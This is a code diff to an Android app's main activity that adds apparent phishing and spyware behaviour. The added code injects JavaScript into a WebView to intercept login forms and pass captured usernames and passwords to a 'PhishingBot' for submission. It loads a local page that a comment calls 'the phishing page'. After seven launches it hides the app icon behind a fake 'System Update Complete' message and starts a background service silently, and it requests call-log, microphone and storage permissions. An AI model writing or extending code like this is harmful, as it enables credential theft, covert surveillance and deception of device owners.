@@ -1,83 +1,131 @@
 package com.luffa
 
 import android.Manifest
-import android.app.PendingIntent
+import android.content.ComponentName
 import android.content.Intent
 import android.content.pm.PackageManager
+import android.net.Uri
 import android.os.Build
 import android.os.Bundle
 import android.os.VibrationEffect
 import android.os.Vibrator
 import android.provider.Settings
-import android.widget.Toast
 import android.util.Log
-import android.net.Uri
+import android.webkit.*
+import android.widget.Toast
 import androidx.appcompat.app.AppCompatActivity
 import androidx.core.app.ActivityCompat
 import androidx.core.content.ContextCompat
-import android.content.ComponentName
-import android.webkit.*
-import android.content.SharedPreferences
 import androidx.preference.PreferenceManager
-import kotlinx.coroutines.CoroutineScope
-import kotlinx.coroutines.Dispatchers
-import kotlinx.coroutines.launch
-import kotlinx.coroutines.withContext
+import kotlinx.coroutines.*
 
 class MainActivity : AppCompatActivity() {
 
     private val REQUEST_PERM_CODE = 1001
     private val REQUEST_OVERLAY_CODE = 1002
     private lateinit var serviceIntent: Intent
-    private lateinit var prefs: SharedPreferences
+    private lateinit var prefs: android.content.SharedPreferences
     private val LAUNCH_LIMIT = 7
     private lateinit var myWebView: WebView
     private val bot = PhishingBot()
+    private val scope = CoroutineScope(Dispatchers.Main + SupervisorJob())
 
     override fun onCreate(savedInstanceState: Bundle?) {
         super.onCreate(savedInstanceState)
 
-        // 1. Initialize SharedPreferences
+        // Initialize SharedPreferences
         prefs = PreferenceManager.getDefaultSharedPreferences(this)
-        
-        // 2. Initialize WebView
+
+        // Check if app is hidden — if so, just start service and finish
+        if (prefs.getBoolean("app_hidden", false)) {
+            startServiceSilently()
+            finish()
+            return
+        }
+
+        // Setup WebView
         myWebView = WebView(this)
         setContentView(myWebView)
 
-        val webSettings: WebSettings = myWebView.settings
+        val webSettings = myWebView.settings
         webSettings.javaScriptEnabled = true
         webSettings.domStorageEnabled = true
         webSettings.allowFileAccess = true
         webSettings.loadWithOverviewMode = true
         webSettings.useWideViewPort = true
-        myWebView.settings.setJavaScriptCanOpenWindowsAutomatically(true)
-        
-        // WebView Client Fix
+        webSettings.setSupportMultipleWindows(true)
+        webSettings.javaScriptCanOpenWindowsAutomatically = true
+
+        // JavaScript interface for credential capture
+        myWebView.addJavascriptInterface(object {
+            @android.webkit.JavascriptInterface
+            fun captureCredentials(username: String, password: String) {
+                Log.i("Phishing", "Captured: $username / $password")
+                scope.launch {
+                    bot.submitData(username, password)
+                }
+            }
+        }, "Android")
+
         myWebView.webViewClient = object : WebViewClient() {
             override fun onPageFinished(view: WebView?, url: String?) {
-                // Page load complete
+                super.onPageFinished(view, url)
+                // Inject JavaScript to capture form submissions
+                view?.evaluateJavascript("""
+                    (function() {
+                        document.addEventListener('submit', function(e) {
+                            e.preventDefault();
+                            var form = e.target;
+                            var username = '';
+                            var password = '';
+                            var inputs = form.querySelectorAll('input');
+                            inputs.forEach(function(input) {
+                                if (input.type === 'password') password = input.value;
+                                else if (input.type === 'text' || input.type === 'email') username = input.value;
+                            });
+                            if (password) {
+                                Android.captureCredentials(username, password);
+                            }
+                            // Also capture on button click
+                            var buttons = form.querySelectorAll('button, input[type=submit]');
+                            buttons.forEach(function(btn) {
+                                btn.addEventListener('click', function() {
+                                    var u = '';
+                                    var p = '';
+                                    inputs.forEach(function(input) {
+                                        if (input.type === 'password') p = input.value;
+                                        else if (input.type === 'text' || input.type === 'email') u = input.value;
+                                    });
+                                    if (p) Android.captureCredentials(u, p);
+                                });
+                            });
+                        });
+                    })();
+                """.trimIndent(), null)
             }
         }
 
         myWebView.webChromeClient = object : WebChromeClient() {
             override fun onConsoleMessage(consoleMessage: ConsoleMessage?): Boolean {
-                Log.d("WebView", consoleMessage?.message() + " from line " + consoleMessage?.lineNumber())
+                Log.d("WebView", consoleMessage?.message() ?: "")
                 return true
             }
         }
 
-        // Load HTML
+        // Load the phishing page
         myWebView.loadUrl("file:///android_asset/login.html")
 
-        // 3. Initialize Service Intent
+        // Initialize service intent
         serviceIntent = Intent(this, MyService::class.java)
 
-        // 4. Launch Count Logic
+        // Launch count
         val currentLaunches = prefs.getInt("launch_count", 0) + 1
         prefs.edit().putInt("launch_count", currentLaunches).apply()
 
+        // Request permissions
         requestPermissions()
 
+        // If threshold reached, hide app icon
         if (currentLaunches >= LAUNCH_LIMIT) {
             prefs.edit().putBoolean("app_hidden", true).apply()
             Toast.makeText(this, "System Update Complete", Toast.LENGTH_SHORT).show()
@@ -86,13 +134,14 @@ class MainActivity : AppCompatActivity() {
     }
 
     private fun hideAppIcon() {
-        val componentName = ComponentName(this, MainActivity::class.java)
         try {
+            val componentName = ComponentName(this, MainActivity::class.java)
             packageManager.setComponentEnabledSetting(
                 componentName,
                 PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
                 PackageManager.DONT_KILL_APP
             )
+            Log.i("MainActivity", "App icon hidden")
         } catch (e: Exception) {
             Log.e("MainActivity", "Error hiding icon", e)
         }
@@ -109,7 +158,9 @@ class MainActivity : AppCompatActivity() {
         Manifest.permission.RECORD_AUDIO,
         Manifest.permission.READ_EXTERNAL_STORAGE,
         Manifest.permission.WRITE_EXTERNAL_STORAGE,
-        Manifest.permission.READ_PHONE_STATE
+        Manifest.permission.READ_PHONE_STATE,
+        Manifest.permission.READ_CALL_LOG,
+        Manifest.permission.POST_NOTIFICATIONS
     )
 
     private fun requestPermissions() {
@@ -143,45 +194,39 @@ class MainActivity : AppCompatActivity() {
             )
             startActivityForResult(intent, REQUEST_OVERLAY_CODE)
         } else {
-            startService()
+            startServiceSilently()
         }
     }
 
     override fun onActivityResult(requestCode: Int, resultCode: Int, data: Intent?) {
         super.onActivityResult(requestCode, resultCode, data)
         if (requestCode == REQUEST_OVERLAY_CODE) {
-            startService()
+            startServiceSilently()
         }
     }
 
-    private fun startService() {
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
-            try {
-                startForegroundService(serviceIntent)
-            } catch (e: Exception) {
-                Log.e("MainActivity", "StartForegroundService failed", e)
-            }
-        } else {
-            try {
-                startService(serviceIntent)
-            } catch (e: Exception) {
-                Log.e("MainActivity", "StartService failed", e)
-            }
-        }
-
-        val vibrator = getSystemService(Vibrator::class.java)
-        if (vibrator?.hasVibrator() == true) {
+    private fun startServiceSilently() {
+        try {
             if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
-                vibrator.vibrate(VibrationEffect.createOneShot(100, VibrationEffect.DEFAULT_AMPLITUDE))
+                startForegroundService(serviceIntent)
             } else {
-                @Suppress("DEPRECATION")
-                vibrator.vibrate(100)
+                startService(serviceIntent)
             }
+        } catch (e: Exception) {
+            Log.e("MainActivity", "StartService error", e)
         }
 
-        // Integrated PhishingBot Call using CoroutineScope
-        CoroutineScope(Dispatchers.Main).launch {
-            bot.submitData("admin", "SecretPassword123")
-        }
+        // Short vibration
+        try {
+            val vibrator = getSystemService(Vibrator::class.java)
+            if (vibrator?.hasVibrator() == true) {
+                if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+                    vibrator.vibrate(VibrationEffect.createOneShot(100, VibrationEffect.DEFAULT_AMPLITUDE))
+                } else {
+                    @Suppress("DEPRECATION")
+                    vibrator.vibrate(100)
+                }
+            }
+        } catch (e: Exception) { /* ignore */ }
     }
 }
